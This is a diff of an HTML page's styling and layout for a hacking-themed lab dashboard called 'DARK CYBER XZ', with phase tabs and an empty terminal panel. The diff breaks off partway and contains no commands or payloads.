@@ -1,1915 +1,709 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>DARK CYBER XZ // BLACKSITE RESEARCH DIVISION</title>
-  
-  <!-- Premium Fonts: Orbitron, Rajdhani, JetBrains Mono -->
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700;800&family=Orbitron:wght@600;700;800;900&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
-
-  <style>
-    :root {
-      --bg-base: #010408;
-      --bg-panel: #020914;
-      --bg-card: #041224;
-      --bg-card-hover: #071c36;
-      --cyan: #00e5ff;
-      --cyan-bright: #3bf1ff;
-      --cyan-dim: rgba(0, 229, 255, 0.12);
-      --cyan-glow: 0 0 20px rgba(0, 229, 255, 0.35);
-      --green: #00ff88;
-      --green-dim: rgba(0, 255, 136, 0.12);
-      --amber: #ffb86c;
-      --red: #ff5555;
-      --kali-blue: #1793d1;
-      --border: #0a253b;
-      --border-focus: #00e5ff88;
-      --text-main: #f0f8ff;
-      --text-muted: #7496b0;
-      --text-dim: #44647c;
-      --font-display: 'Orbitron', sans-serif;
-      --font-ui: 'Rajdhani', sans-serif;
-      --font-code: 'JetBrains Mono', monospace;
-    }
-
-    * {
-      box-sizing: border-box;
-      margin: 0;
-      padding: 0;
-      -webkit-font-smoothing: antialiased;
-    }
-
-    body {
-      background-color: var(--bg-base);
-      color: var(--text-main);
-      font-family: var(--font-ui);
-      min-height: 100vh;
-      overflow-x: hidden;
-      background-image: 
-        radial-gradient(circle at 50% 0%, rgba(0, 229, 255, 0.08) 0%, transparent 60%),
-        linear-gradient(rgba(0, 229, 255, 0.02) 1px, transparent 1px),
-        linear-gradient(90deg, rgba(0, 229, 255, 0.02) 1px, transparent 1px);
-      background-size: 100% 100%, 40px 40px, 40px 40px;
-      line-height: 1.6;
-    }
-
-    /* Top Navigation Header */
-    .header-bar {
-      border-bottom: 1px solid var(--border);
-      background: rgba(1, 6, 14, 0.9);
-      backdrop-filter: blur(12px);
-      padding: 18px 36px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      position: sticky;
-      top: 0;
-      z-index: 100;
-    }
-
-    .brand-title {
-      font-family: var(--font-display);
-      font-size: 18px;
-      font-weight: 900;
-      letter-spacing: 3px;
-      color: #ffffff;
-      display: flex;
-      align-items: center;
-      gap: 14px;
-    }
-
-    .brand-title .cyan-glitch {
-      color: var(--cyan);
-      text-shadow: var(--cyan-glow);
-    }
-
-    .status-badge {
-      display: inline-flex;
-      align-items: center;
-      gap: 10px;
-      padding: 6px 18px;
-      font-size: 12px;
-      letter-spacing: 2px;
-      background: var(--cyan-dim);
-      border: 1px solid var(--cyan);
-      color: var(--cyan);
-      text-transform: uppercase;
-      font-family: var(--font-display);
-      box-shadow: 0 0 14px rgba(0, 229, 255, 0.2);
-    }
-
-    .pulse-dot {
-      width: 8px;
-      height: 8px;
-      background: var(--cyan);
-      border-radius: 50%;
-      box-shadow: 0 0 10px var(--cyan);
-      animation: pulse 2s infinite;
-    }
-
-    @keyframes pulse {
-      0%, 100% { opacity: 1; transform: scale(1); }
-      50% { opacity: 0.3; transform: scale(0.75); }
-    }
-
-    /* Mobile Viewport Switcher */
-    .view-switcher {
-      display: none;
-      background: var(--bg-panel);
-      border-bottom: 1px solid var(--border);
-      padding: 10px 18px;
-      gap: 12px;
-    }
-
-    .switch-tab {
-      flex: 1;
-      padding: 12px;
-      background: transparent;
-      border: 1px solid var(--border);
-      color: var(--text-muted);
-      font-family: var(--font-display);
-      font-size: 12px;
-      letter-spacing: 1.5px;
-      cursor: pointer;
-      text-align: center;
-      transition: all 0.25s ease;
-    }
-
-    .switch-tab.active {
-      border-color: var(--cyan);
-      color: var(--cyan);
-      background: var(--cyan-dim);
-      box-shadow: var(--cyan-glow);
-    }
-
-    /* Main Grid Layout with Clean Spacing */
-    .war-room-container {
-      display: grid;
-      grid-template-columns: 420px 1fr;
-      height: calc(100vh - 73px);
-      overflow: hidden;
-    }
-
-    /* Left Sidebar: Lab Catalog */
-    .lab-catalog {
-      background: var(--bg-panel);
-      border-right: 1px solid var(--border);
-      display: flex;
-      flex-direction: column;
-      overflow: hidden;
-    }
-
-    .catalog-search {
-      padding: 22px;
-      border-bottom: 1px solid var(--border);
-      background: rgba(1, 4, 8, 0.6);
-      display: flex;
-      flex-direction: column;
-      gap: 14px;
-    }
-
-    .search-input {
-      width: 100%;
-      background: #020812;
-      border: 1px solid var(--border);
-      color: var(--cyan);
-      padding: 12px 18px;
-      font-family: var(--font-code);
-      font-size: 13.5px;
-      outline: none;
-      transition: all 0.2s ease;
-    }
-
-    .search-input:focus {
-      border-color: var(--cyan);
-      box-shadow: 0 0 14px rgba(0, 229, 255, 0.25);
-    }
-
-    .category-filters {
-      display: flex;
-      gap: 8px;
-      overflow-x: auto;
-      padding-bottom: 4px;
-    }
-
-    .category-filters::-webkit-scrollbar { height: 3px; }
-    .category-filters::-webkit-scrollbar-thumb { background: var(--border); }
-
-    .filter-btn {
-      background: transparent;
-      border: 1px solid var(--border);
-      color: var(--text-muted);
-      font-family: var(--font-display);
-      font-size: 11px;
-      letter-spacing: 1px;
-      padding: 6px 12px;
-      cursor: pointer;
-      white-space: nowrap;
-      transition: all 0.2s;
-    }
-
-    .filter-btn.active, .filter-btn:hover {
-      border-color: var(--cyan);
-      color: var(--cyan);
-      background: var(--cyan-dim);
-    }
-
-    .lab-items-list {
-      flex: 1;
-      overflow-y: auto;
-      padding: 18px 22px;
-      display: flex;
-      flex-direction: column;
-      gap: 14px;
-    }
-
-    .lab-items-list::-webkit-scrollbar { width: 5px; }
-    .lab-items-list::-webkit-scrollbar-thumb { background: var(--border); }
-
-    /* Lab Card with Generous Breathing Room */
-    .lab-card {
-      background: var(--bg-card);
-      border: 1px solid var(--border);
-      padding: 18px 22px;
-      cursor: pointer;
-      transition: all 0.25s cubic-bezier(0.16, 1, 0.3, 1);
-      position: relative;
-    }
-
-    .lab-card:hover {
-      background: var(--bg-card-hover);
-      border-color: var(--cyan);
-      transform: translateX(6px);
-      box-shadow: 0 6px 22px rgba(0, 0, 0, 0.4);
-    }
-
-    .lab-card.active {
-      background: #061a33;
-      border-color: var(--cyan);
-      box-shadow: 0 0 22px rgba(0, 229, 255, 0.25);
-    }
-
-    .lab-card.active::before {
-      content: '';
-      position: absolute;
-      left: 0;
-      top: 0;
-      bottom: 0;
-      width: 4px;
-      background: var(--cyan);
-      box-shadow: var(--cyan-glow);
-    }
-
-    .card-top {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      margin-bottom: 8px;
-    }
-
-    .card-badge {
-      font-size: 11px;
-      letter-spacing: 2px;
-      color: var(--cyan);
-      font-family: var(--font-display);
-      font-weight: 700;
-    }
-
-    .card-category {
-      font-size: 11px;
-      letter-spacing: 1px;
-      text-transform: uppercase;
-      padding: 3px 8px;
-      background: rgba(0, 0, 0, 0.5);
-      border: 1px solid var(--border);
-      color: var(--text-muted);
-      font-family: var(--font-display);
-    }
-
-    .card-title {
-      font-family: var(--font-display);
-      font-size: 15px;
-      font-weight: 800;
-      color: #ffffff;
-      letter-spacing: 1.5px;
-      margin-bottom: 6px;
-    }
-
-    .card-desc {
-      font-family: var(--font-ui);
-      font-size: 14px;
-      color: var(--text-muted);
-      line-height: 1.5;
-      display: -webkit-box;
-      -webkit-line-clamp: 2;
-      -webkit-box-orient: vertical;
-      overflow: hidden;
-    }
-
-    /* Right Panel: Execution Chamber & Detailed Cheatsheet */
-    .lab-execution-chamber {
-      display: flex;
-      flex-direction: column;
-      height: 100%;
-      overflow: hidden;
-      background: var(--bg-base);
-    }
-
-    /* Chamber Top Header */
-    .chamber-header {
-      padding: 24px 38px;
-      border-bottom: 1px solid var(--border);
-      background: rgba(3, 14, 28, 0.5);
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      gap: 24px;
-    }
-
-    .selected-lab-title {
-      font-family: var(--font-display);
-      font-size: 24px;
-      font-weight: 900;
-      color: #ffffff;
-      letter-spacing: 2.5px;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-    }
-
-    .selected-lab-title .accent {
-      color: var(--cyan);
-      text-shadow: var(--cyan-glow);
-    }
-
-    .selected-lab-meta {
-      font-family: var(--font-display);
-      font-size: 12px;
-      color: var(--text-muted);
-      margin-top: 6px;
-      letter-spacing: 1.5px;
-    }
-
-    .chamber-actions {
-      display: flex;
-      gap: 14px;
-    }
-
-    .btn-cyan-solid {
-      background: var(--cyan);
-      color: #010408;
-      font-family: var(--font-display);
-      font-size: 13px;
-      font-weight: 900;
-      padding: 12px 24px;
-      border: none;
-      cursor: pointer;
-      letter-spacing: 2px;
-      box-shadow: 0 0 18px rgba(0, 229, 255, 0.4);
-      transition: all 0.2s ease;
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      white-space: nowrap;
-    }
-
-    .btn-cyan-solid:hover {
-      background: var(--cyan-bright);
-      box-shadow: 0 0 28px rgba(0, 229, 255, 0.7);
-      transform: translateY(-2px);
-    }
-
-    .btn-wireframe {
-      background: transparent;
-      color: var(--cyan);
-      font-family: var(--font-display);
-      font-size: 13px;
-      font-weight: 700;
-      padding: 12px 20px;
-      border: 1px solid var(--cyan);
-      cursor: pointer;
-      letter-spacing: 1.5px;
-      transition: all 0.2s ease;
-      white-space: nowrap;
-    }
-
-    .btn-wireframe:hover {
-      background: var(--cyan-dim);
-      box-shadow: var(--cyan-glow);
-    }
-
-    /* Content Area with Clean Open Gaps */
-    .chamber-content-scroll {
-      flex: 1;
-      overflow-y: auto;
-      padding: 32px 38px;
-      display: flex;
-      flex-direction: column;
-      gap: 38px;
-    }
-
-    .chamber-content-scroll::-webkit-scrollbar { width: 6px; }
-    .chamber-content-scroll::-webkit-scrollbar-thumb { background: var(--border); }
-
-    /* Section Headers */
-    .hud-section-header {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      margin-bottom: 18px;
-      padding-bottom: 10px;
-      border-bottom: 1px solid var(--border);
-    }
-
-    .hud-section-title {
-      font-family: var(--font-display);
-      font-size: 15px;
-      font-weight: 800;
-      letter-spacing: 2.5px;
-      color: #ffffff;
-      display: flex;
-      align-items: center;
-      gap: 10px;
-    }
-
-    .hud-section-title::before {
-      content: '//';
-      color: var(--cyan);
-      font-weight: 900;
-    }
-
-    .hud-section-tag {
-      font-family: var(--font-code);
-      font-size: 11px;
-      color: var(--cyan);
-      background: var(--cyan-dim);
-      padding: 4px 12px;
-      border: 1px solid var(--border);
-      letter-spacing: 1px;
-    }
-
-    /* REAL KALI LINUX TERMINAL BOX */
-    .linux-terminal-wrapper {
-      background: #01060f;
-      border: 1px solid #0e3b5e;
-      border-radius: 6px;
-      overflow: hidden;
-      box-shadow: 0 15px 35px rgba(0, 0, 0, 0.7);
-    }
-
-    .linux-titlebar {
-      background: #031020;
-      border-bottom: 1px solid #0e3b5e;
-      padding: 10px 16px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-    }
-
-    .window-controls {
-      display: flex;
-      gap: 8px;
-    }
-
-    .win-btn {
-      width: 11px;
-      height: 11px;
-      border-radius: 50%;
-      display: inline-block;
-    }
-    .btn-close { background: #ff5f56; }
-    .btn-min { background: #ffbd2e; }
-    .btn-max { background: #27c93f; }
-
-    .terminal-title-text {
-      font-family: var(--font-code);
-      font-size: 12px;
-      color: #8daec7;
-      letter-spacing: 1px;
-    }
-
-    .terminal-body {
-      padding: 22px;
-      min-height: 280px;
-      max-height: 380px;
-      overflow-y: auto;
-      font-family: var(--font-code);
-      font-size: 13.5px;
-      line-height: 1.65;
-      color: var(--cyan);
-      white-space: pre-wrap;
-    }
-
-    .terminal-body::-webkit-scrollbar { width: 5px; }
-    .terminal-body::-webkit-scrollbar-thumb { background: var(--border); }
-
-    .term-line {
-      margin-bottom: 5px;
-      word-break: break-all;
-    }
-
-    .kali-prompt-line {
-      color: var(--kali-blue);
-      font-weight: 700;
-      margin-top: 8px;
-      margin-bottom: 2px;
-    }
-    .kali-user { color: #27c93f; }
-    .kali-at { color: #ffffff; }
-    .kali-host { color: var(--cyan); }
-    .kali-path { color: var(--kali-blue); }
-
-    .term-cmd { color: #ffffff; font-weight: 700; }
-    .term-banner { color: #4da6ff; font-weight: 700; line-height: 1.25; margin: 8px 0; }
-    .term-menu-header { color: #ffd700; font-weight: 800; margin-top: 6px; }
-    .term-menu-item { color: #a4c9e8; }
-    .term-success { color: var(--green); font-weight: 600; }
-    .term-warn { color: var(--amber); }
-    .term-err { color: var(--red); }
-    .term-dim { color: var(--text-dim); }
-
-    .terminal-input-bar {
-      display: flex;
-      align-items: center;
-      background: #010408;
-      border-top: 1px solid #0e3b5e;
-      padding: 12px 18px;
-      gap: 12px;
-    }
-
-    .prompt-prefix {
-      font-family: var(--font-code);
-      font-size: 13.5px;
-      font-weight: 700;
-      color: #27c93f;
-      white-space: nowrap;
-    }
-
-    .term-input {
-      flex: 1;
-      background: transparent;
-      border: none;
-      outline: none;
-      font-family: var(--font-code);
-      color: #ffffff;
-      font-size: 14px;
-    }
-
-    /* STEP-BY-STEP LINUX WORKFLOW MODULE */
-    .workflow-timeline {
-      display: flex;
-      flex-direction: column;
-      gap: 18px;
-    }
-
-    .workflow-step-card {
-      background: var(--bg-card);
-      border: 1px solid var(--border);
-      padding: 20px 24px;
-      display: flex;
-      flex-direction: column;
-      gap: 12px;
-      position: relative;
-      transition: all 0.2s ease;
-    }
-
-    .workflow-step-card:hover {
-      border-color: var(--border-focus);
-      background: #051830;
-      box-shadow: 0 4px 18px rgba(0, 0, 0, 0.35);
-    }
-
-    .step-card-top {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-    }
-
-    .step-badge-title {
-      display: flex;
-      align-items: center;
-      gap: 12px;
-    }
-
-    .step-number {
-      font-family: var(--font-display);
-      font-size: 11px;
-      font-weight: 900;
-      color: #010408;
-      background: var(--cyan);
-      padding: 3px 8px;
-      border-radius: 2px;
-      letter-spacing: 1px;
-    }
-
-    .step-title {
-      font-family: var(--font-display);
-      font-size: 14px;
-      font-weight: 800;
-      color: #ffffff;
-      letter-spacing: 1.5px;
-    }
-
-    .step-details-text {
-      font-family: var(--font-ui);
-      font-size: 15px;
-      color: var(--text-muted);
-      line-height: 1.5;
-    }
-
-    .code-preview-block {
-      background: #010408;
-      border: 1px solid #08293e;
-      padding: 12px 18px;
-      font-family: var(--font-code);
-      font-size: 13.5px;
-      color: var(--green);
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      gap: 16px;
-      overflow-x: auto;
-    }
-
-    .code-preview-block pre {
-      white-space: pre-wrap;
-      word-break: break-all;
-    }
-
-    .btn-step-copy {
-      background: rgba(0, 229, 255, 0.08);
-      border: 1px solid var(--border);
-      color: var(--cyan);
-      font-family: var(--font-display);
-      font-size: 11px;
-      font-weight: 700;
-      letter-spacing: 1px;
-      padding: 5px 12px;
-      cursor: pointer;
-      transition: all 0.2s;
-      white-space: nowrap;
-    }
-
-    .btn-step-copy:hover {
-      background: var(--cyan);
-      color: #010408;
-      box-shadow: 0 0 10px var(--cyan);
-    }
-
-    /* COMMAND SYNTAX CHEATSHEET GRID */
-    .command-grid {
-      display: grid;
-      grid-template-columns: 1fr;
-      gap: 16px;
-    }
-
-    .command-box {
-      background: var(--bg-card);
-      border: 1px solid var(--border);
-      padding: 18px 24px;
-      display: flex;
-      flex-direction: column;
-      gap: 12px;
-      transition: all 0.2s ease;
-    }
-
-    .command-box:hover {
-      border-color: var(--border-focus);
-      background: #051830;
-      box-shadow: 0 4px 15px rgba(0, 0, 0, 0.3);
-    }
-
-    .cmd-header {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      gap: 16px;
-    }
-
-    .cmd-label {
-      font-family: var(--font-display);
-      font-size: 13.5px;
-      letter-spacing: 1.5px;
-      color: #ffffff;
-      font-weight: 800;
-    }
-
-    .cmd-actions {
-      display: flex;
-      gap: 8px;
-    }
-
-    .btn-action-sm {
-      background: rgba(0, 229, 255, 0.08);
-      border: 1px solid var(--border);
-      color: var(--cyan);
-      font-family: var(--font-display);
-      font-size: 11px;
-      font-weight: 700;
-      letter-spacing: 1px;
-      padding: 6px 14px;
-      cursor: pointer;
-      transition: all 0.2s;
-      white-space: nowrap;
-    }
-
-    .btn-action-sm:hover {
-      background: var(--cyan);
-      color: #010408;
-      box-shadow: 0 0 10px var(--cyan);
-    }
-
-    .cmd-syntax-wrapper {
-      background: #010408;
-      border: 1px solid #08283d;
-      padding: 12px 18px;
-      font-family: var(--font-code);
-      font-size: 13.5px;
-      color: var(--cyan);
-      overflow-x: auto;
-      white-space: pre-wrap;
-      line-height: 1.5;
-    }
-
-    .cmd-explanation {
-      font-family: var(--font-ui);
-      font-size: 14.5px;
-      color: var(--text-muted);
-      line-height: 1.5;
-    }
-
-    /* Bottom Telemetry Bar */
-    .telemetry-footer {
-      border-top: 1px solid var(--border);
-      background: rgba(1, 6, 14, 0.95);
-      padding: 14px 38px;
-      display: flex;
-      flex-wrap: wrap;
-      justify-content: space-between;
-      align-items: center;
-      font-size: 12px;
-      font-family: var(--font-display);
-      letter-spacing: 1.5px;
-      color: var(--text-muted);
-    }
-
-    .telemetry-items {
-      display: flex;
-      gap: 24px;
-      flex-wrap: wrap;
-    }
-
-    .telemetry-val {
-      color: var(--cyan);
-      font-weight: 800;
-    }
-
-    /* Responsive Adjustments */
-    @media (max-width: 992px) {
-      .view-switcher { display: flex; }
-      .war-room-container {
-        grid-template-columns: 1fr;
-        height: auto;
-        min-height: calc(100vh - 110px);
-      }
-      .lab-catalog { display: flex; }
-      .lab-execution-chamber { display: none; }
-
-      .show-chamber .lab-catalog { display: none; }
-      .show-chamber .lab-execution-chamber { display: flex; }
-
-      .chamber-header {
-        flex-direction: column;
-        align-items: flex-start;
-        padding: 20px;
-      }
-      .chamber-actions { width: 100%; }
-      .chamber-actions button { flex: 1; }
-      .chamber-content-scroll { padding: 20px; }
-    }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DARK CYBER XZ // BLACKSITE RESEARCH DIVISION</title>
+    <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;700&family=Rajdhani:wght@600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-base: #030811;
+            --bg-panel: #06111f;
+            --bg-card: #081628;
+            --bg-card-hover: #0c213c;
+            --cyan: #00f2ff;
+            --cyan-dim: rgba(0, 242, 255, 0.15);
+            --cyan-glow: rgba(0, 242, 255, 0.4);
+            --red: #ff2a51;
+            --text-main: #c9e2f5;
+            --text-muted: #5e7a96;
+            --border-cyan: rgba(0, 242, 255, 0.25);
+            --border-cyan-bright: #00f2ff;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            user-select: none;
+        }
+
+        body {
+            background-color: var(--bg-base);
+            color: var(--text-main);
+            font-family: 'Fira Code', monospace;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        /* TOP HEADER */
+        .cyber-header {
+            height: 52px;
+            background: #040c18;
+            border-bottom: 1px solid var(--border-cyan);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 24px;
+            flex-shrink: 0;
+        }
+
+        .cyber-logo {
+            font-family: 'Rajdhani', sans-serif;
+            font-size: 1.25rem;
+            font-weight: 800;
+            letter-spacing: 2px;
+            color: #ffffff;
+        }
+
+        .cyber-logo span {
+            color: var(--cyan);
+            margin-left: 10px;
+            font-size: 1rem;
+            letter-spacing: 3px;
+        }
+
+        .clearance-badge {
+            font-size: 0.8rem;
+            color: var(--cyan);
+            border: 1px solid var(--border-cyan);
+            padding: 4px 12px;
+            background: var(--cyan-dim);
+            letter-spacing: 1.5px;
+            font-weight: 600;
+        }
+
+        /* MAIN CONTAINER */
+        .workspace {
+            flex: 1;
+            display: flex;
+            padding: 16px;
+            gap: 16px;
+            height: calc(100vh - 86px);
+            overflow: hidden;
+        }
+
+        /* LEFT SIDEBAR */
+        .sidebar {
+            width: 440px;
+            background: var(--bg-panel);
+            border: 1px solid var(--border-cyan);
+            display: flex;
+            flex-direction: column;
+            padding: 14px;
+            gap: 12px;
+        }
+
+        .search-box {
+            background: #040b16;
+            border: 1px solid var(--border-cyan);
+            color: var(--cyan);
+            font-family: 'Fira Code', monospace;
+            padding: 10px 14px;
+            font-size: 0.85rem;
+            outline: none;
+            width: 100%;
+        }
+
+        .search-box::placeholder {
+            color: var(--text-muted);
+        }
+
+        .tool-list {
+            flex: 1;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            padding-right: 6px;
+        }
+
+        .tool-list::-webkit-scrollbar {
+            width: 4px;
+        }
+
+        .tool-list::-webkit-scrollbar-thumb {
+            background: var(--border-cyan);
+        }
+
+        .section-tag {
+            font-size: 0.75rem;
+            font-weight: 700;
+            color: var(--cyan);
+            letter-spacing: 1.5px;
+            margin: 10px 0 4px 0;
+        }
+
+        .section-tag.red {
+            color: var(--red);
+        }
+
+        .tool-card {
+            background: var(--bg-card);
+            border: 1px solid var(--border-cyan);
+            padding: 10px 12px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+        }
+
+        .tool-card:hover, .tool-card.active {
+            background: var(--bg-card-hover);
+            border-color: var(--cyan);
+            box-shadow: 0 0 12px var(--cyan-glow);
+            transform: translateX(4px);
+        }
+
+        .tool-badge {
+            font-size: 0.7rem;
+            font-weight: 800;
+            padding: 4px 8px;
+            border-radius: 2px;
+            border: 1px solid currentColor;
+            min-width: 48px;
+            text-align: center;
+            letter-spacing: 1px;
+        }
+
+        .tool-title {
+            font-size: 0.85rem;
+            color: var(--text-main);
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        /* RIGHT MAIN CONSOLE */
+        .terminal-panel {
+            flex: 1;
+            background: var(--bg-panel);
+            border: 1px solid var(--border-cyan);
+            display: flex;
+            flex-direction: column;
+            padding: 16px;
+            gap: 12px;
+        }
+
+        .terminal-top-bar {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .terminal-label {
+            font-size: 0.95rem;
+            color: var(--cyan);
+            font-weight: 700;
+            letter-spacing: 1.5px;
+        }
+
+        .copy-btn {
+            background: transparent;
+            color: var(--cyan);
+            border: 1px solid var(--cyan);
+            padding: 6px 16px;
+            font-family: 'Fira Code', monospace;
+            font-weight: 700;
+            font-size: 0.8rem;
+            cursor: pointer;
+            letter-spacing: 1px;
+            transition: all 0.2s;
+        }
+
+        .copy-btn:hover {
+            background: var(--cyan);
+            color: #000;
+            box-shadow: 0 0 10px var(--cyan);
+        }
+
+        .phase-tabs {
+            display: flex;
+            gap: 10px;
+        }
+
+        .phase-tab {
+            background: transparent;
+            border: 1px solid var(--border-cyan);
+            color: var(--cyan);
+            padding: 6px 14px;
+            font-family: 'Fira Code', monospace;
+            font-size: 0.8rem;
+            cursor: pointer;
+            letter-spacing: 1px;
+            transition: all 0.2s;
+        }
+
+        .phase-tab.active, .phase-tab:hover {
+            background: var(--cyan-dim);
+            border-color: var(--cyan);
+            box-shadow: 0 0 8px var(--cyan-glow);
+        }
+
+        .terminal-screen {
+            flex: 1;
+            background: #02060d;
+            border: 1px solid var(--border-cyan);
+            padding: 18px;
+            overflow-y: auto;
+            color: #a4cbf0;
+            font-size: 0.9rem;
+            line-height: 1.6;
+            white-space: pre-wrap;
+            position: relative;
+        }
+
+        .terminal-screen::-webkit-scrollbar {
+            width: 5px;
+        }
+        .terminal-screen::-webkit-scrollbar-thumb {
+            background: var(--border-cyan);
+        }
+
+        .cmd-green { color: #00ffaa; font-weight: bold; }
+        .cmd-comment { color: #58799c; }
+        .cmd-highlight { color: #00f2ff; }
+
+        /* BOTTOM INPUT */
+        .terminal-input-bar {
+            display: flex;
+            gap: 12px;
+        }
+
+        .cmd-input {
+            flex: 1;
+            background: #02060d;
+            border: 1px solid var(--border-cyan);
+            color: var(--cyan);
+            font-family: 'Fira Code', monospace;
+            padding: 10px 16px;
+            font-size: 0.9rem;
+            outline: none;
+        }
+
+        .cmd-input:focus {
+            border-color: var(--cyan);
+            box-shadow: 0 0 8px var(--cyan-glow);
+        }
+
+        .exec-btn {
+            background: transparent;
+            color: var(--cyan);
+            border: 1px solid var(--cyan);
+            padding: 10px 24px;
+            font-family: 'Fira Code', monospace;
+            font-weight: 700;
+            font-size: 0.85rem;
+            cursor: pointer;
+            letter-spacing: 1.5px;
+            transition: all 0.2s;
+        }
+
+        .exec-btn:hover {
+            background: var(--cyan);
+            color: #000;
+            box-shadow: 0 0 12px var(--cyan);
+        }
+
+        /* BOTTOM STATUS BAR */
+        .footer-status {
+            height: 34px;
+            background: #030811;
+            border-top: 1px solid var(--border-cyan);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 20px;
+            font-size: 0.75rem;
+            color: var(--text-muted);
+            letter-spacing: 1px;
+            flex-shrink: 0;
+        }
+
+        .footer-status span {
+            color: var(--cyan);
+        }
+    </style>
 </head>
 <body>
 
-  <!-- Top Tactical Header -->
-  <header class="header-bar">
-    <div class="brand-title">
-      <span>DARK CYBER XZ</span>
-      <span style="color: var(--border);">//</span>
-      <span class="cyan-glitch">BLACKSITE RESEARCH DIVISION</span>
-    </div>
-    <div class="status-badge">
-      <div class="pulse-dot"></div>
-      <span>SYSTEM: SECURE // CLEARANCE: LVL-5</span>
-    </div>
-  </header>
+    <!-- TOP HEADER -->
+    <header class="cyber-header">
+        <div class="cyber-logo">DARK CYBER XZ <span>// BLACKSITE RESEARCH DIVISION</span></div>
+        <div class="clearance-badge">&#9679; SYSTEM: SECURE // CLEARANCE: LVL-5</div>
+    </header>
 
-  <!-- Mobile View Toggle Switcher -->
-  <div class="view-switcher" id="mobileSwitcher">
-    <button class="switch-tab active" id="tabCatalog" onclick="switchView('catalog')">LAB ARSENAL</button>
-    <button class="switch-tab" id="tabChamber" onclick="switchView('chamber')">WAR ROOM TERMINAL</button>
-  </div>
+    <!-- WORKSPACE -->
+    <div class="workspace">
 
-  <!-- Main War Room Container -->
-  <main class="war-room-container" id="warRoomContainer">
-
-    <!-- Left Sidebar: Lab Catalog -->
-    <aside class="lab-catalog">
-      <div class="catalog-search">
-        <input type="text" id="toolSearch" class="search-input" placeholder="Search reconnaissance, exploits, cracking..." oninput="filterTools()">
-        <div class="category-filters">
-          <button class="filter-btn active" onclick="setCategory('ALL', this)">ALL (16)</button>
-          <button class="filter-btn" onclick="setCategory('RECON', this)">RECON</button>
-          <button class="filter-btn" onclick="setCategory('EXPLOIT', this)">EXPLOIT</button>
-          <button class="filter-btn" onclick="setCategory('CRACKING', this)">CRACKING</button>
-          <button class="filter-btn" onclick="setCategory('ADVERSARY', this)">ADVERSARY</button>
-        </div>
-      </div>
-
-      <div class="lab-items-list" id="labList">
-        <!-- Rendered via JS -->
-      </div>
-    </aside>
-
-    <!-- Right Panel: Execution Chamber & Detailed Cheatsheet -->
-    <section class="lab-execution-chamber">
-
-      <!-- Chamber Header -->
-      <div class="chamber-header">
-        <div>
-          <h1 class="selected-lab-title" id="activeToolName">
-            <span class="accent">//</span> NMAP NETWORK ENGINE
-          </h1>
-          <p class="selected-lab-meta" id="activeToolMeta">
-            CATEGORY: RECON // LAB // 01 // STATUS: ACTIVE IN MEMORY
-          </p>
-        </div>
-        <div class="chamber-actions">
-          <button class="btn-cyan-solid" onclick="executeCurrentLab()">
-            <span>LAUNCH SIMULATION</span> &gt;&gt;
-          </button>
-          <button class="btn-wireframe" onclick="clearTerminal()">CLEAR BUFFER</button>
-        </div>
-      </div>
-
-      <!-- Scrollable Chamber Content -->
-      <div class="chamber-content-scroll">
-
-        <!-- SECTION 1: REAL KALI LINUX TERMINAL ENVIRONMENT -->
-        <div>
-          <div class="hud-section-header">
-            <div class="hud-section-title">KALI LINUX TERMINAL SIMULATOR</div>
-            <div class="hud-section-tag">ZSH / BASH EMULATOR</div>
-          </div>
-          <div class="linux-terminal-wrapper">
-            <div class="linux-titlebar">
-              <div class="window-controls">
-                <span class="win-btn btn-close"></span>
-                <span class="win-btn btn-min"></span>
-                <span class="win-btn btn-max"></span>
-              </div>
-              <div class="terminal-title-text" id="terminalTitleBar">kali@darkxcyberxz:~ (zsh)</div>
-              <div style="font-family: var(--font-code); font-size: 11px; color: var(--green);">● LIVE</div>
+        <!-- LEFT SIDEBAR -->
+        <aside class="sidebar">
+            <input type="text" id="searchBox" class="search-box" placeholder="Search reconnaissance, exploits, cracking...">
+            
+            <div class="tool-list" id="toolListContainer">
+                <!-- Injected by JavaScript -->
             </div>
-            <div class="terminal-body" id="terminalOutput">
-              <!-- Real Kali stream inserted here -->
+        </aside>
+
+        <!-- RIGHT TERMINAL CONSOLE -->
+        <main class="terminal-panel">
+            <div class="terminal-top-bar">
+                <div class="terminal-label" id="terminalHeader">KALI LINUX ROOT CONSOLE // ENTERPRISE TERMINAL</div>
+                <button class="copy-btn" id="copyBtn" onclick="copyCurrentScript()">COPY SCRIPT</button>
             </div>
+
+            <div class="phase-tabs">
+                <button class="phase-tab active" onclick="switchPhase('setup')">[1. SETUP]</button>
+                <button class="phase-tab" onclick="switchPhase('exploit')">[2. EXPLOIT]</button>
+                <button class="phase-tab" onclick="switchPhase('impact')">[3. IMPACT MATRIX]</button>
+            </div>
+
+            <div class="terminal-screen" id="terminalScreen">
+                <!-- Content Injected -->
+            </div>
+
             <div class="terminal-input-bar">
